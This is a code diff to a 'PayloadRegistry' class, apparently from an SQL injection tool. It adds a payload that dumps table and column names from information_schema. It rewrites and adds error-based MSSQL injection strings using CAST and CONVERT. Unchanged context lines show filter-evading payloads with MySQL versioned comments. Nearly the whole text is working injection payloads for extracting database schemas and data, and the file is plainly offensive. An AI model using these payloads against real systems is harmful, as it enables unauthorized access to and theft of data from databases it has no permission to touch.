@@ -74,6 +74,7 @@ class PayloadRegistry:
         "(select(@x)from(select(@x:=0x00),(select(0)from(information_schema.columns)where(table_schema=database())and(0x00)in(@x:=concat(@x,0x3c6c693e,table_name,0x3a3a,column_name))))x)",
         "(select(@x)/*!50000from*/(/*!50000select*/(@x:=0x00),(select(0)/*!From*/(/*!50000information_schema.columns*/)/*!50000where*/(table_schema=database/**_**/())and(0x00)in(@x:=/*!50000coNcat*/(@x,0x3c6c693e,/*!50000table_name*/,0x3a3a,/*!50000column_name*/))))x)",
         "(Select+export_set(5,@:=0,(select+count(*)from(information_schema.columns)where@:=export_set(5,export_set(5,@,table_name,0x3c6c693e,2),column_name,0x3a3a,2)),@,2))",
+        "(select+group_concat(0x3c6c693e,table_name,0x3a3a,column_name)+from+information_schema.columns+where+table_schema=database())",
     )
 
     SCHEMA_QUERIES: Tuple[str, ...] = (
@@ -97,8 +98,9 @@ class PayloadRegistry:
         "+AND+(select+1+from(select+count(*),concat(0x7e,({expr}),0x7e,floor(rand(0)*2))x+from+information_schema.tables+group+by+x)a)--+",
         "'+AND+extractvalue(1,concat(0x7e,({expr}),0x7e))--+",
         "'+AND+updatexml(1,concat(0x7e,({expr}),0x7e),1)--+",
-        "+AND+1=CAST(CONCAT(0x7e,({expr}),0x7e)+AS+INT)--+",
-        "+AND+1=CONVERT(INT,CONCAT(0x7e,({expr}),0x7e))--+",
+        "+AND+1=CAST(CHAR(126)+CAST(({expr})+AS+varchar(4000))+CHAR(126)+AS+int)--+",
+        "+AND+1=CONVERT(int,CHAR(126)+CAST(({expr})+AS+varchar(4000))+CHAR(126))--+",
+        "'+AND+1=CONVERT(int,CHAR(126)+CAST(({expr})+AS+varchar(4000))+CHAR(126))--+",
     )
 
     LOGIN_BYPASS_PAYLOADS: Tuple[str, ...] = (
